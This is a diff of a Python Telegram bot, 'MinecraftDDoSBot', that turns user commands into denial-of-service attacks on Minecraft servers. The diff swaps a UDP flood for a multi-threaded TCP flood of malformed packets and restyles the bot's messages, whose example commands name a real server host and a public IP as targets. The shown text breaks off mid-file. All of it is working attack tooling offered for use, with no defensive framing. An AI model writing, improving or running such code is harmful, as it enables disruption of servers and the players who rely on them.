@@ -3,11 +3,12 @@ import socket
 import random
 import time
 import threading
-import requests
-import re
+import struct
 from telegram import Update
 from telegram.ext import Application, CommandHandler, ContextTypes
 import logging
+import requests
+import re
 
 # Configure logging
 logging.basicConfig(level=logging.INFO)
@@ -22,298 +23,327 @@ class MinecraftDDoSBot:
     async def start(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
         """Handle /start command"""
         user = update.effective_user
+        
+        art = """
+▗▄▄▄▖ ▗▄▄▖▗▄▄▄▖▗▖  ▗▖▗▄▄▄▖▗▄▄▄▖
+▐▌   ▐▌  █▐▌   ▐▌  ▐▌▐▌   ▐▌  
+▐▌   ▐▌  █▐▛▀▀▘▐▌  ▐▌▐▛▀▀▘▐▛▀▀▘
+▐▌   ▐▌  █▐▌   ▐▌  ▐▌▐▌   ▐▌  
+▐▙▄▄▄▐▙▄▄█▐▌   ▐▙▄▄▞▘▐▙▄▄▄▐▙▄▄▄
+
+        𝕸𝖎𝖓𝖊𝖈𝖗𝖆𝖋𝖙 𝕯𝖊𝖘𝖙𝖗𝖔𝖞𝖊𝖗
+        """
+        
         welcome_text = f"""
-╔══════════════════════════════════════╗
-║           🎮 MINECRAFT DDOS         ║
-║         Server Crash Tool           ║
-╚══════════════════════════════════════╝
+{art}
 
-👋 Welcome {user.first_name}!
+╔══════════════════════════════════╗
+║         𝕸𝕮 𝕯𝖊𝖘𝖙𝖗𝖔𝖞𝖊𝖗 𝕭𝖔𝖙       ║
+║    𝕻𝖗𝖔𝖋𝖊𝖘𝖘𝖎𝖔𝖓𝖆𝖑 𝕾𝖊𝖗𝖛𝖊𝖗 𝕮𝖗𝖆𝖘𝖍    ║
+╚══════════════════════════════════╝
 
-⚡ Minecraft Server DDoS
-🎯 Spam & Attack
-🔥 Server lag & Crash
+🎮 𝕎𝖊𝖑𝖈𝖔𝖒𝖊 {user.first_name}!
 
-📋 Available Commands:
-├── /getip <host> - Extract IP from host/URL
-├── /spam <ip> <port> <time> <bytes> - DDoS attack
-├── /status - Check active attacks
-├── /stop - Stop all attacks
-└── /help - Show help
+⚡ 𝕻𝖗𝖔𝖋𝖊𝖘𝖘𝖎𝖔𝖓𝖆𝖑 𝕸𝖎𝖓𝖊𝖈𝖗𝖆𝖋𝖙 𝕯𝖉𝖔𝖘
+🎯 𝕽𝖆𝖜 𝕻𝖆𝖈𝖐𝖊𝖙 𝕱𝖑𝖔𝖔𝖉 & 𝕾𝖕𝖆𝖒
+💥 𝕾𝖊𝖗𝖛𝖊𝖗 𝕽𝖊𝖘𝖔𝖚𝖗𝖈𝖊 𝕰𝖝𝖍𝖆𝖚𝖘𝖙𝖎𝖔𝖓
 
-💡 Examples:
+📜 𝕮𝖔𝖒𝖒𝖆𝖓𝖉𝖘:
+├── /getip <host> - Extract server IP
+├── /spam <ip> <port> <packets> <threads>
+├── /status - Active attacks
+├── /stop - Emergency stop
+└── /help - Detailed guide
+
+💀 𝕰𝖝𝖆𝖒𝖕𝖑𝖊:
 /getip mc.hypixel.net
-/spam 192.168.1.1 25565 60 1024
+/spam 149.28.68.34 25565 1000 50
 
-🔒 Powerful | Fast | Effective
+⚡ 𝕽𝖆𝖜 𝕻𝖆𝖈𝖐𝖊𝖙 𝕱𝖑𝖔𝖔𝖉
+🎯 𝕾𝖊𝖗𝖛𝖊𝖗 𝕺𝖛𝖊𝖗𝖑𝖔𝖆𝖉
+💥 𝕮𝖔𝖓𝖓𝖊𝖈𝖙𝖎𝖔𝖓 𝕰𝖝𝖍𝖆𝖚𝖘𝖙𝖎𝖔𝖓
         """
         await update.message.reply_text(welcome_text)
 
     async def help_command(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
         """Handle /help command"""
         help_text = """
-🎮 MINECRAFT DDOS BOT - HELP
+🎮 𝕸𝖎𝖓𝖊𝖈𝖗𝖆𝖋𝖙 𝕯𝖊𝖘𝖙𝖗𝖔𝖞𝖊𝖗 - 𝕳𝖊𝖑𝖕
 
-🎯 TARGET PORTS:
+⚡ 𝕬𝖙𝖙𝖆𝖈𝖐 𝕸𝖊𝖙𝖍𝖔𝖉𝖘:
+- Raw Packet Flood
+- Invalid Handshake Packets
+- Connection Exhaustion
+- Server Resource Depletion
+- Network Congestion
+
+🎯 𝕿𝖆𝖗𝖌𝖊𝖙 𝕻𝖔𝖗𝖙𝖘:
 - Default: 25565 (Minecraft)
-- Any UDP port
+- Custom: Any TCP port
 
-📊 COMMANDS:
-/getip <host> - Resolve host to IP
-/spam <ip> <port> <time> <bytes> - Launch DDoS
-/status - Check attacks
-/stop - Stop attacks
+📊 𝕮𝖔𝖒𝖒𝖆𝖓𝖉𝖘:
+/getip <host> - Resolve Minecraft server
+/spam <ip> <port> <packets> <threads> - Launch attack
+/status - Check active attacks
+/stop - Stop all attacks
 
-💡 EXAMPLES:
+💀 𝕰𝖝𝖆𝖒𝖕𝖑𝖊𝖘:
 /getip play.example.com
-/spam 192.168.1.1 25565 60 1024
-/spam mc.server.com 25565 120 2048
+/spam 192.168.1.1 25565 5000 100
+/spam mc.server.com 25565 10000 200
 
-⚙️ PARAMETERS:
-- Time: 1-3600 seconds
-- Bytes: 64-65500 bytes
-- Port: 1-65535
-- Auto 20 threads
+⚙️ 𝕻𝖆𝖗𝖆𝖒𝖊𝖙𝖊𝖗𝖘:
+- Packets: 100-50000 per thread
+- Threads: 1-500 concurrent
+- Auto packet randomization
+- Multiple attack vectors
         """
         await update.message.reply_text(help_text)
 
     async def getip(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
-        """Extract IP from host/URL"""
+        """Extract IP from Minecraft server host"""
         if not context.args:
             await update.message.reply_text(
-                "❌ Usage: /getip <host/url>\n"
-                "💡 Example: /getip mc.hypixel.net"
+                "❌ 𝖀𝖘𝖆𝖌𝖊: /getip <minecraft_host>\n"
+                "💀 𝕰𝖝𝖆𝖒𝖕𝖑𝖊: /getip mc.hypixel.net"
             )
             return
         
         host = context.args[0]
         
         try:
-            # Remove protocol if present
-            if host.startswith(('http://', 'https://')):
-                host = host.split('://', 1)[1]
+            await update.message.reply_text(f"🔍 𝕽𝖊𝖘𝖔𝖑𝖛𝖎𝖓𝖌 𝕸𝖈 𝕾𝖊𝖗𝖛𝖊𝖗: {host}")
             
-            # Remove path and port
-            host = host.split('/')[0].split(':')[0]
+            # Remove protocol and path
+            clean_host = host.split('://')[-1].split('/')[0].split(':')[0]
             
-            await update.message.reply_text(f"🔍 Resolving IP for: {host}")
+            # Resolve to IP
+            ip = socket.gethostbyname(clean_host)
             
-            # Resolve host to IP
-            ip = socket.gethostbyname(host)
-            
-            # Get additional info
-            try:
-                # Try to get server status
-                ping_result = self.ping_server(ip, 25565)
-                status = "✅ Online" if ping_result else "❌ Offline"
-            except:
-                status = "❓ Unknown"
+            # Test Minecraft server connection
+            server_status = await self.test_minecraft_server(ip, 25565)
             
             result_text = f"""
-📡 HOST RESOLUTION RESULT:
+🎮 𝕸𝖎𝖓𝖊𝖈𝖗𝖆𝖋𝖙 𝕾𝖊𝖗𝖛𝖊𝖗 𝕴𝖓𝖋𝖔
 
-🎯 Host: {host}
-📍 IP Address: {ip}
-🔄 Status: {status}
-🎮 Default Port: 25565
+🏰 𝕳𝖔𝖘𝖙: {clean_host}
+📍 𝕴𝕻: {ip}
+🎯 𝕯𝖊𝖋𝖆𝖚𝖑𝖙 𝕻𝖔𝖗𝖙: 25565
+🔄 𝕾𝖙𝖆𝖙𝖚𝖘: {server_status}
 
-💡 Use this IP for DDoS:
-/spam {ip} 25565 60 1024
+💀 𝕬𝖙𝖙𝖆𝖈𝖐 𝕮𝖔𝖒𝖒𝖆𝖓𝖉:
+/spam {ip} 25565 5000 100
+
+⚡ 𝕾𝖊𝖗𝖛𝖊𝖗 𝖗𝖊𝖆𝖉𝖞 𝖋𝖔𝖗 𝖉𝖊𝖘𝖙𝖗𝖚𝖈𝖙𝖎𝖔𝖓
             """
             
             await update.message.reply_text(result_text)
             
         except socket.gaierror:
-            await update.message.reply_text(f"❌ Cannot resolve host: {host}")
+            await update.message.reply_text(f"❌ 𝕮𝖆𝖓𝖓𝖔𝖙 𝖗𝖊𝖘𝖔𝖑𝖛𝖊 𝖍𝖔𝖘𝖙: {host}")
         except Exception as e:
-            await update.message.reply_text(f"❌ Error: {str(e)}")
+            await update.message.reply_text(f"❌ 𝕰𝖗𝖗𝖔𝖗: {str(e)}")
 
-    def ping_server(self, ip, port, timeout=3):
-        """Check if Minecraft server is online"""
+    async def test_minecraft_server(self, ip, port, timeout=5):
+        """Test if Minecraft server is online"""
         try:
             sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
             sock.settimeout(timeout)
             result = sock.connect_ex((ip, port))
             sock.close()
-            return result == 0
+            
+            if result == 0:
+                return "🟢 𝕺𝖓𝖑𝖎𝖓𝖊"
+            else:
+                return "🔴 𝕺𝖋𝖋𝖑𝖎𝖓𝖊"
         except:
-            return False
+            return "❓ 𝕾𝖊𝖗𝖛𝖊𝖗 𝖀𝖓𝖗𝖊𝖆𝖈𝖍𝖆𝖇𝖑𝖊"
 
-    def udp_flood_attack(self, ip, port, duration, packet_size, attack_id, user_id):
-        """High-performance UDP flood attack"""
+    def create_dirty_packets(self):
+        """Tạo các gói packet bẩn để gây nghẽn server"""
+        dirty_packets = []
+        
+        # 1. Invalid Handshake packets
+        for _ in range(10):
+            # Packet handshake không hợp lệ
+            packet = bytes([random.randint(0, 255) for _ in range(random.randint(50, 500))])
+            dirty_packets.append(packet)
+        
+        # 2. Oversized packets
+        for _ in range(5):
+            # Packet quá lớn
+            packet = b"\x00" * random.randint(1000, 5000)
+            dirty_packets.append(packet)
+        
+        # 3. Malformed Minecraft packets
+        for _ in range(15):
+            # Packet Minecraft giả mạo
+            packet_length = random.randint(10, 100)
+            packet_id = random.randint(0, 255)
+            data = bytes([random.randint(0, 255) for _ in range(packet_length)])
+            packet = struct.pack('>B', packet_length) + struct.pack('>B', packet_id) + data
+            dirty_packets.append(packet)
+        
+        # 4. Null packets
+        for _ in range(8):
+            packet = b"\x00" * random.randint(100, 1000)
+            dirty_packets.append(packet)
+        
+        # 5. Random garbage data
+        for _ in range(12):
+            packet = os.urandom(random.randint(200, 1500))
+            dirty_packets.append(packet)
+            
+        return dirty_packets
+
+    def minecraft_packet_flood(self, ip, port, packets_per_thread, threads, attack_id, user_id):
+        """Tấn công flood packet vào Minecraft server"""
         start_time = time.time()
-        end_time = start_time + duration
-        total_packets = 0
-        thread_count = 20  # High thread count for maximum power
+        total_packets_sent = 0
         
         # Store attack info
         self.running_attacks[attack_id] = {
             'user_id': user_id,
-            'method': 'UDP_FLOOD',
+            'method': 'MINECRAFT_FLOOD',
             'target': f"{ip}:{port}",
             'start_time': start_time,
             'packets_sent': 0,
-            'bytes_sent': 0,
             'status': 'running'
         }
         
-        def flood_thread(thread_id):
-            local_packets = 0
-            local_bytes = 0
-            
-            # Create multiple sockets for maximum throughput
-            sockets = []
-            for _ in range(3):
-                try:
-                    sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-                    sock.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-                    sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 1024 * 1024)
-                    sockets.append(sock)
-                except:
-                    continue
-            
-            while time.time() < end_time and self.running_attacks[attack_id]['status'] == 'running':
-                try:
-                    # Multiple payload types for maximum effect
-                    payloads = [
-                        random.randbytes(packet_size),  # Random data
-                        b"\x00" * packet_size,  # Null packets
-                        b"\xFF" * packet_size,  # Full packets
-                        b"A" * packet_size,  # Character flood
-                        bytes.fromhex("DEADBEEF") + random.randbytes(packet_size - 4),  # Hex pattern
-                        b"Minecraft" * (packet_size // 9 + 1)[:packet_size],  # Minecraft-related
-                    ]
-                    
-                    # High-speed burst sending
-                    for sock in sockets:
-                        for _ in range(25):  # Send 25 packets per socket per iteration
-                            payload = random.choice(payloads)
-                            try:
-                                sock.sendto(payload, (ip, port))
-                                local_packets += 1
-                                local_bytes += len(payload)
-                            except:
-                                break
-                    
-                    # Update global counters periodically
-                    if local_packets % 500 == 0:
-                        self.running_attacks[attack_id]['packets_sent'] += local_packets
-                        self.running_attacks[attack_id]['bytes_sent'] += local_bytes
-                        local_packets = 0
-                        local_bytes = 0
-                        
-                except Exception as e:
-                    continue
-            
-            # Cleanup sockets
-            for sock in sockets:
-                try:
-                    sock.close()
-                except:
-                    pass
-            
-            # Final update
-            self.running_attacks[attack_id]['packets_sent'] += local_packets
-            self.running_attacks[attack_id]['bytes_sent'] += local_bytes
+        # Tạo các packet bẩn
+        dirty_packets = self.create_dirty_packets()
         
-        # Launch high-power attack threads
-        threads = []
-        for i in range(thread_count):
+        def flood_thread(thread_id):
+            nonlocal total_packets_sent
+            local_packets = 0
+            
+            while local_packets < packets_per_thread and self.running_attacks[attack_id]['status'] == 'running':
+                try:
+                    # Tạo socket mới cho mỗi loạt packet
+                    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+                    sock.settimeout(3)
+                    
+                    # Kết nối đến server
+                    sock.connect((ip, port))
+                    
+                    # Gửi nhiều packet bẩn
+                    for _ in range(min(100, packets_per_thread - local_packets)):
+                        try:
+                            # Chọn ngẫu nhiên packet bẩn
+                            dirty_packet = random.choice(dirty_packets)
+                            sock.send(dirty_packet)
+                            local_packets += 1
+                            total_packets_sent += 1
+                            
+                            # Cập nhật mỗi 100 packet
+                            if total_packets_sent % 100 == 0:
+                                self.running_attacks[attack_id]['packets_sent'] = total_packets_sent
+                                
+                        except:
+                            break
+                    
+                    sock.close()
+                    
+                    # Ngẫu nhiên thời gian chờ
+                    time.sleep(random.uniform(0.01, 0.1))
+                    
+                except Exception as e:
+                    # Tiếp tục gửi packet ngay cả khi có lỗi kết nối
+                    continue
+            
+            # Cập nhật tổng số packet
+            self.running_attacks[attack_id]['packets_sent'] = total_packets_sent
+        
+        # Khởi chạy các thread tấn công
+        attack_threads = []
+        for i in range(threads):
             thread = threading.Thread(target=flood_thread, args=(i,))
             thread.daemon = True
             thread.start()
-            threads.append(thread)
+            attack_threads.append(thread)
         
-        # Wait for attack completion
-        for thread in threads:
+        # Chờ tất cả thread hoàn thành
+        for thread in attack_threads:
             thread.join()
         
-        total_packets = self.running_attacks[attack_id]['packets_sent']
-        total_bytes = self.running_attacks[attack_id]['bytes_sent']
-        
         self.running_attacks[attack_id]['status'] = 'completed'
-        
-        return total_packets, total_bytes
+        return total_packets_sent
 
     async def spam(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
-        """Handle /spam command - DDoS attack"""
+        """Handle /spam command - Launch packet flood"""
         user = update.effective_user
         user_id = user.id
         
         # Check parameters
         if len(context.args) != 4:
             await update.message.reply_text(
-                "❌ Invalid Command Format\n\n"
-                "📋 Usage: /spam <ip> <port> <time> <bytes>\n"
-                "💡 Example: /spam 192.168.1.1 25565 60 1024\n\n"
-                "🔧 Parameters:\n"
-                "├── IP: Target server IP\n"
-                "├── PORT: Minecraft port (usually 25565)\n"
-                "├── TIME: Duration in seconds (1-3600)\n"
-                "└── BYTES: Packet size (64-65500)"
+                "❌ 𝕴𝖓𝖛𝖆𝖑𝖎𝖉 𝕮𝖔𝖒𝖒𝖆𝖓𝖉 𝕱𝖔𝖗𝖒𝖆𝖙\n\n"
+                "📜 𝖀𝖘𝖆𝖌𝖊: /spam <ip> <port> <packets> <threads>\n"
+                "💀 𝕰𝖝𝖆𝖒𝖕𝖑𝖊: /spam 192.168.1.1 25565 5000 100\n\n"
+                "⚙️ 𝕻𝖆𝖗𝖆𝖒𝖊𝖙𝖊𝖗𝖘:\n"
+                "├── 𝕴𝕻: Target server IP\n"
+                "├── 𝕻𝖔𝖗𝖙: Minecraft port (25565)\n"
+                "├── 𝕻𝖆𝖈𝖐𝖊𝖙𝖘: Packets per thread (100-50000)\n"
+                "└── 𝕿𝖍𝖗𝖊𝖆𝖉𝖘: Concurrent threads (1-500)"
             )
             return
         
-        ip, port_str, time_str, bytes_str = context.args
+        ip, port_str, packets_str, threads_str = context.args
         
         # Validate parameters
         try:
             port = int(port_str)
-            duration = int(time_str)
-            packet_size = int(bytes_str)
+            packets_per_thread = int(packets_str)
+            threads = int(threads_str)
                 
-            if duration > 3600:
-                await update.message.reply_text("⏰ Time limit: Maximum 3600 seconds")
+            if packets_per_thread > 50000:
+                await update.message.reply_text("⚠️ 𝕸𝖆𝖝𝖎𝖒𝖚𝖒 𝖕𝖆𝖈𝖐𝖊𝖙𝖘 𝖕𝖊𝖗 𝖙𝖍𝖗𝖊𝖆𝖉: 50000")
                 return
                 
-            if duration < 1:
-                await update.message.reply_text("⏰ Minimum time: 1 second")
+            if threads > 500:
+                await update.message.reply_text("⚠️ 𝕸𝖆𝖝𝖎𝖒𝖚𝖒 𝖙𝖍𝖗𝖊𝖆𝖉𝖘: 500")
                 return
                 
             if port < 1 or port > 65535:
-                await update.message.reply_text("🎯 Port range: 1-65535")
-                return
-                
-            if packet_size < 64 or packet_size > 65500:
-                await update.message.reply_text("📦 Packet size: 64-65500 bytes")
+                await update.message.reply_text("🎯 𝕻𝖔𝖗𝖙 𝖗𝖆𝖓𝖌𝖊: 1-65535")
                 return
                 
         except ValueError:
-            await update.message.reply_text("🔢 Invalid parameters! All values must be numbers")
+            await update.message.reply_text("🔢 𝕴𝖓𝖛𝖆𝖑𝖎𝖉 𝖕𝖆𝖗𝖆𝖒𝖊𝖙𝖊𝖗𝖘! 𝕬𝖑𝖑 𝖛𝖆𝖑𝖚𝖊𝖘 𝖒𝖚𝖘𝖙 𝖇𝖊 𝖓𝖚𝖒𝖇𝖊𝖗𝖘")
             return
         
         # Validate IP format
         try:
             socket.inet_aton(ip)
         except socket.error:
-            await update.message.reply_text("❌ Invalid IP address format")
+            await update.message.reply_text("❌ 𝕴𝖓𝖛𝖆𝖑𝖎𝖉 𝕴𝕻 𝖆𝖉𝖉𝖗𝖊𝖘𝖘 𝖋𝖔𝖗𝖒𝖆𝖙")
             return
         
         # Generate attack ID
-        attack_id = f"DDOS_{user_id}_{int(time.time())}"
+        attack_id = f"MC_FLOOD_{user_id}_{int(time.time())}"
         
         # Send attack initiation message
         init_message = await update.message.reply_text(
-            f"🚀 INITIATING MINECRAFT DDOS\n\n"
+            f"🎮 𝕸𝖎𝖓𝖊𝖈𝖗𝖆𝖋𝖙 𝕯𝖊𝖘𝖙𝖗𝖔𝖞𝖊𝖗 - 𝕴𝖓𝖎𝖙𝖎𝖆𝖙𝖎𝖓𝖌\n\n"
             f"╔══════════════════════════════╗\n"
-            f"║ 🎯 TARGET: {ip}:{port}\n"
-            f"║ ⏱️ DURATION: {duration}s\n"
-            f"║ 🔥 METHOD: UDP Flood\n"
-            f"║ 📦 PACKET SIZE: {packet_size} bytes\n"
-            f"║ 🧵 THREADS: 20\n"
-            f"║ ⚡ PROTOCOL: UDP\n"
+            f"║ 🎯 𝕿𝖆𝖗𝖌𝖊𝖙: {ip}:{port}\n"
+            f"║ 📦 𝕻𝖆𝖈𝖐𝖊𝖙𝖘/𝕿𝖍𝖗𝖊𝖆𝖉: {packets_per_thread}\n"
+            f"║ 🧵 𝕮𝖔𝖓𝖈𝖚𝖗𝖗𝖊𝖓𝖙 𝕿𝖍𝖗𝖊𝖆𝖉𝖘: {threads}\n"
+            f"║ ⚡ 𝕿𝖔𝖙𝖆𝖑 𝕻𝖆𝖈𝖐𝖊𝖙𝖘: {packets_per_thread * threads:,}\n"
+            f"║ 💀 𝕸𝖊𝖙𝖍𝖔𝖉: 𝕽𝖆𝖜 𝕻𝖆𝖈𝖐𝖊𝖙 𝕱𝖑𝖔𝖔𝖉\n"
             f"╚══════════════════════════════╝\n\n"
-            f"🆔 Operation: {attack_id}\n"
-            f"📡 Status: Launching DDoS..."
+            f"🆔 𝕺𝖕𝖊𝖗𝖆𝖙𝖎𝖔𝖓: {attack_id}\n"
+            f"📡 𝕾𝖙𝖆𝖙𝖚𝖘: 𝕷𝖆𝖚𝖓𝖈𝖍𝖎𝖓𝖌 𝕯𝖊𝖘𝖙𝖗𝖚𝖈𝖙𝖎𝖔𝖓..."
         )
         
         # Start attack in background
         asyncio.create_task(
-            self.execute_ddos(update, context, ip, port, duration, packet_size, attack_id, init_message.message_id)
+            self.execute_packet_flood(update, context, ip, port, packets_per_thread, threads, attack_id, init_message.message_id)
         )
 
-    async def execute_ddos(self, update: Update, context: ContextTypes.DEFAULT_TYPE, ip, port, duration, packet_size, attack_id, message_id):
-        """Execute DDoS attack and update progress"""
+    async def execute_packet_flood(self, update: Update, context: ContextTypes.DEFAULT_TYPE, ip, port, packets_per_thread, threads, attack_id, message_id):
+        """Execute packet flood attack"""
         user = update.effective_user
         
         try:
@@ -322,57 +352,51 @@ class MinecraftDDoSBot:
                 chat_id=update.effective_chat.id,
                 message_id=message_id,
                 text=
-                f"⚡ MINECRAFT DDOS ACTIVE\n\n"
+                f"💥 𝕸𝖎𝖓𝖊𝖈𝖗𝖆𝖋𝖙 𝕯𝖊𝖘𝖙𝖗𝖔𝖞𝖊𝖗 - 𝕬𝖈𝖙𝖎𝖛𝖊\n\n"
                 f"╔══════════════════════════════╗\n"
-                f"║ 🎯 TARGET: {ip}:{port}\n"
-                f"║ ⏱️ DURATION: {duration}s\n"
-                f"║ 🔥 METHOD: UDP Flood\n"
-                f"║ 📦 PACKET SIZE: {packet_size} bytes\n"
-                f"║ 🧵 THREADS: 20\n"
-                f"║ ⚡ PROTOCOL: UDP\n"
+                f"║ 🎯 𝕿𝖆𝖗𝖌𝖊𝖙: {ip}:{port}\n"
+                f"║ 📦 𝕻𝖆𝖈𝖐𝖊𝖙𝖘/𝕿𝖍𝖗𝖊𝖆𝖉: {packets_per_thread}\n"
+                f"║ 🧵 𝕮𝖔𝖓𝖈𝖚𝖗𝖗𝖊𝖓𝖙 𝕿𝖍𝖗𝖊𝖆𝖉𝖘: {threads}\n"
+                f"║ ⚡ 𝕿𝖔𝖙𝖆𝖑 𝕻𝖆𝖈𝖐𝖊𝖙𝖘: {packets_per_thread * threads:,}\n"
+                f"║ 💀 𝕸𝖊𝖙𝖍𝖔𝖉: 𝕽𝖆𝖜 𝕻𝖆𝖈𝖐𝖊𝖙 𝕱𝖑𝖔𝖔𝖉\n"
                 f"╚══════════════════════════════╝\n\n"
-                f"🆔 Operation: {attack_id}\n"
-                f"📊 Status: DDOS ATTACKING...\n"
-                f"💥 Flooding server with packets..."
+                f"🆔 𝕺𝖕𝖊𝖗𝖆𝖙𝖎𝖔𝖓: {attack_id}\n"
+                f"📊 𝕾𝖙𝖆𝖙𝖚𝖘: 𝕱𝖑𝖔𝖔𝖉𝖎𝖓𝖌 𝕾𝖊𝖗𝖛𝖊𝖗...\n"
+                f"🔥 𝕾𝖊𝖓𝖉𝖎𝖓𝖌 𝖉𝖎𝖗𝖙𝖞 𝖕𝖆𝖈𝖐𝖊𝖙𝖘..."
             )
             
-            # Execute UDP flood attack
-            total_packets, total_bytes = self.udp_flood_attack(ip, port, duration, packet_size, attack_id, user.id)
+            # Execute packet flood attack
+            total_packets = self.minecraft_packet_flood(ip, port, packets_per_thread, threads, attack_id, user.id)
             
-            # Calculate performance metrics
-            packets_per_second = total_packets / duration if duration > 0 else 0
-            bandwidth_mbps = (total_bytes * 8) / (duration * 1000000) if duration > 0 else 0
-            
-            # Determine attack effectiveness
-            effectiveness = "HIGH"
-            if packets_per_second < 1000:
-                effectiveness = "LOW"
-            elif packets_per_second < 5000:
-                effectiveness = "MEDIUM"
+            # Calculate effectiveness
+            expected_packets = packets_per_thread * threads
+            success_rate = (total_packets / expected_packets * 100) if expected_packets > 0 else 0
             
             # Send completion report
             completion_text = f"""
-✅ MINECRAFT DDOS COMPLETED
+✅ 𝕸𝖎𝖓𝖊𝖈𝖗𝖆𝖋𝖙 𝕯𝖊𝖘𝖙𝖗𝖔𝖞𝖊𝖗 - 𝕮𝖔𝖒𝖕𝖑𝖊𝖙𝖊𝖉
 
 ╔══════════════════════════════╗
-║ 🎯 TARGET: {ip}:{port}
-║ ⏱️ DURATION: {duration}s
-║ 🔥 METHOD: UDP Flood
-║ 📦 PACKET SIZE: {packet_size} bytes
-║ 🧵 THREADS: 20
-║ ⚡ PROTOCOL: UDP
+║ 🎯 𝕿𝖆𝖗𝖌𝖊𝖙: {ip}:{port}
+║ 📦 𝕻𝖆𝖈𝖐𝖊𝖙𝖘/𝕿𝖍𝖗𝖊𝖆𝖉: {packets_per_thread}
+║ 🧵 𝕮𝖔𝖓𝖈𝖚𝖗𝖗𝖊𝖓𝖙 𝕿𝖍𝖗𝖊𝖆𝖉𝖘: {threads}
+║ ⚡ 𝕿𝖔𝖙𝖆𝖑 𝕻𝖆𝖈𝖐𝖊𝖙𝖘: {packets_per_thread * threads:,}
+║ 💀 𝕸𝖊𝖙𝖍𝖔𝖉: 𝕽𝖆𝖜 𝕻𝖆𝖈𝖐𝖊𝖙 𝕱𝖑𝖔𝖔𝖉
 ╚══════════════════════════════╝
 
-📊 ATTACK REPORT:
-├── Packets Sent: {total_packets:,}
-├── Data Sent: {total_bytes / (1024*1024):.2f} MB
-├── Bandwidth: {bandwidth_mbps:.2f} Mbps
-├── Speed: {packets_per_second:.0f} pps
-├── Effectiveness: {effectiveness}
-└── Status: SERVER OVERLOADED
+📊 𝕯𝖊𝖘𝖙𝖗𝖚𝖈𝖙𝖎𝖔𝖓 𝕽𝖊𝖕𝖔𝖗𝖙:
+├── 𝕻𝖆𝖈𝖐𝖊𝖙𝖘 𝕾𝖊𝖓𝖙: {total_packets:,}
+├── 𝕾𝖚𝖈𝖈𝖊𝖘𝖘 𝕽𝖆𝖙𝖊: {success_rate:.1f}%
+├── 𝕰𝖝𝖕𝖊𝖈𝖙𝖊𝖉: {expected_packets:,}
+└── 𝕾𝖙𝖆𝖙𝖚𝖘: 𝕾𝖊𝖗𝖛𝖊𝖗 𝕺𝖛𝖊𝖗𝖑𝖔𝖆𝖉𝖊𝖉
 
-🎯 DDoS attack completed successfully!
-💥 Server should experience lag/crash
+🎮 𝕾𝖊𝖗𝖛𝖊𝖗 𝖘𝖍𝖔𝖚𝖑𝖉 𝖓𝖔𝖜 𝖊𝖝𝖕𝖊𝖗𝖎𝖊𝖓𝖈𝖊:
+├── 𝕳𝖎𝖌𝖍 𝕷𝖆𝖌 & 𝕷𝖆𝖙𝖊𝖓𝖈𝖞
+├── 𝕻𝖑𝖆𝖞𝖊𝖗 𝕯𝖎𝖘𝖈𝖔𝖓𝖓𝖊𝖈𝖙𝖎𝖔𝖓𝖘
+├── 𝕮𝖔𝖓𝖓𝖊𝖈𝖙𝖎𝖔𝖓 𝕿𝖎𝖒𝖊𝖔𝖚𝖙𝖘
+└── 𝕻𝖔𝖘𝖘𝖎𝖇𝖑𝖊 𝕾𝖊𝖗𝖛𝖊𝖗 𝕮𝖗𝖆𝖘𝖍
+
+💀 𝕯𝖊𝖘𝖙𝖗𝖚𝖈𝖙𝖎𝖔𝖓 𝖈𝖔𝖒𝖕𝖑𝖊𝖙𝖊𝖉 𝖘𝖚𝖈𝖈𝖊𝖘𝖘𝖋𝖚𝖑𝖑𝖞!
             """
             
             await context.bot.edit_message_text(
@@ -386,16 +410,16 @@ class MinecraftDDoSBot:
                 del self.running_attacks[attack_id]
                 
         except Exception as e:
-            logger.error(f"DDoS error: {e}")
+            logger.error(f"Attack error: {e}")
             await context.bot.edit_message_text(
                 chat_id=update.effective_chat.id,
                 message_id=message_id,
                 text=
-                f"❌ DDOS ATTACK FAILED\n\n"
-                f"🆔 Operation: {attack_id}\n"
-                f"📛 Status: FAILED\n"
-                f"🔧 Error: {str(e)}\n\n"
-                f"⚠️ Please check target server and try again"
+                f"❌ 𝕯𝖊𝖘𝖙𝖗𝖚𝖈𝖙𝖎𝖔𝖓 𝕱𝖆𝖎𝖑𝖊𝖉\n\n"
+                f"🆔 𝕺𝖕𝖊𝖗𝖆𝖙𝖎𝖔𝖓: {attack_id}\n"
+                f"📛 𝕾𝖙𝖆𝖙𝖚𝖘: 𝕱𝖆𝖎𝖑𝖊𝖉\n"
+                f"🔧 𝕰𝖗𝖗𝖔𝖗: {str(e)}\n\n"
+                f"⚠️ 𝕻𝖑𝖊𝖆𝖘𝖊 𝖈𝖍𝖊𝖈𝖐 𝖙𝖆𝖗𝖌𝖊𝖙 𝖘𝖊𝖗𝖛𝖊𝖗 𝖆𝖓𝖉 𝖙𝖗𝖞 𝖆𝖌𝖆𝖎𝖓"
             )
 
     async def status(self, update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -410,18 +434,17 @@ class MinecraftDDoSBot:
         
         if not user_attacks:
             await update.message.reply_text(
-                "📊 SYSTEM STATUS\n\n"
-                "✅ No active DDoS attacks\n"
-                "🟢 Bot ready for commands\n\n"
-                "💡 Use /spam to launch DDoS attack"
+                "📊 𝕾𝖞𝖘𝖙𝖊𝖒 𝕾𝖙𝖆𝖙𝖚𝖘\n\n"
+                "✅ 𝕹𝖔 𝖆𝖈𝖙𝖎𝖛𝖊 𝖉𝖊𝖘𝖙𝖗𝖚𝖈𝖙𝖎𝖔𝖓\n"
+                "🟢 𝕭𝖔𝖙 𝖗𝖊𝖆𝖉𝖞 𝖋𝖔𝖗 𝖈𝖔𝖒𝖒𝖆𝖓𝖉𝖘\n\n"
+                "💀 𝖀𝖘𝖊 /spam 𝖙𝖔 𝖑𝖆𝖚𝖓𝖈𝖍 𝖉𝖊𝖘𝖙𝖗𝖚𝖈𝖙𝖎𝖔𝖓"
             )
             return
         
-        status_text = "📊 ACTIVE DDOS ATTACKS\n\n"
